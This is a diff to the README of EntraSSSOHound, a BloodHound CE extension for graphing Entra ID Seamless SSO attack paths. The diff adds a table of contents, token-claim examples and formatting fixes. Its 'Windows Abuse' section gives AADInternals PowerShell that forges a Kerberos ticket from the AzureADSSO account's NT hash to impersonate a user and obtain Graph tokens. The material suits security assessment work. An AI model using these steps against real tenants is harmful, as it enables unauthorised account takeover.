@@ -5,6 +5,18 @@
 ![Python 3](https://badgen.net/badge/python/3/blue)
 [![Apache 2.0 License](https://img.shields.io/badge/License-Apache%202.0-green.svg)](LICENSE)
 
+## Table of Contents
+
+- [Overview](#overview)
+- [SSSO Overview](#ssso-overview)
+- [Collected Data](#collected-data)
+- [Nodes and Edges](#nodes-and-edges)
+- [Usage](#usage)
+- [Useful Queries](#useful-queries)
+- [Windows Abuse](#windows-abuse)
+- [Known Issues](#known-issues)
+- [References](#references)
+
 # Overview
 
 Entra ID Seamless Single Sign-On (Seamless SSO) is a feature that non-interactively signs users into cloud applications whenever they are connected to Active Directory. EntraSSSOHound extends BloodHound CE with OpenGraph-format coverage, modeling how Active Directory computers can compromise synced Entra ID users through the trust established between the trusted on-premises computer and Entra ID.
@@ -108,40 +120,58 @@ There are four requirements for SSSO edges to exist:
 
 Create a new virtual environment
 
-```
+```bash
 python3 -m venv .venv
 source .venv/bin/activate
 ```
 
 Install requirements
 
-```
+```bash
 pip install -r requirements.txt
 ```
 
 Copy the .env.example file to .env
 
-```
+```bash
 cp .env.example .env
 ```
 
 Generate an API key for a BH user and save the values in the appropriate variables in the .env file
 
-```
+```bash
 BH_URL = "PATH TO YOUR BH INSTANCE"
 TOKEN_ID = "ID OF TOKEN FROM THE PREVIOUS STEP"
 TOKEN_KEY = "KEY FROM PREVIOUS STEP"
 ```
 
-You need to obtain a token for the registration endpoint which can be done with the following command:
+You need to obtain a token for the registration endpoint which can be done with the following command. You can use whatever took you want but the resource server must be https://proxy.cloudwebappproxy.net/registerapp and the client must be "cb1056e2-e479-49de-ae31-7812af012ed8".
 
 ```
 roadtx auth -c cb1056e2-e479-49de-ae31-7812af012ed8 -r https://proxy.cloudwebappproxy.net/registerapp -u username@domain.com --tokens-stdout | jq '.accessToken'
 ```
 
+Here is an example of the claims in the access token:
+
+```json
+{
+  ...
+  "aud": "https://proxy.cloudwebappproxy.net/registerapp",
+  "acr": "1",
+  "amr": [
+    "pwd"
+  ],
+  "appid": "cb1056e2-e479-49de-ae31-7812af012ed8",
+  "appidacr": "0",
+  "idtyp": "user",
+  "scp": "user_impersonation",
+  ...
+}
+```
+
 Set the token in the .env file
 
-```
+```bash
 MSAPPPROXY_TOKEN = "eyJY0...."
 ```
 
@@ -153,7 +183,7 @@ Set the output file to the desired filename.
 ./collect.py --upload
 ```
 
-## Option B: Run the colletor and manually upload the file:
+## Option B: Run the collector and manually upload the file:
 
 ```
 ./collect.py
@@ -184,9 +214,9 @@ RETURN p
 
 # Windows Abuse
 
-This step assumes that the NT hash of the AzureADSSO account has already been obtained. In this example, a token is acquired for Microsoft Graph, but any resource server will work as long asthe application is supported.
+This step assumes that the NT hash of the AzureADSSO account has already been obtained. In this example, a token is acquired for Microsoft Graph, but any resource server will work as long as the application is supported.
 
-```
+```powershell
 Import-Module AADInternals
 $ticket = New-AADIntKerberosTicket -SidString <SID OF TARGET USER> -Hash <NT HASH OF COMPUTER ACCOUNT>
 $accessToken = Get-AADIntAccessTokenForMSGraph -KerberosTicket $ticket -Domain <DOMAIN OF COMPUTER ACCOUNT>
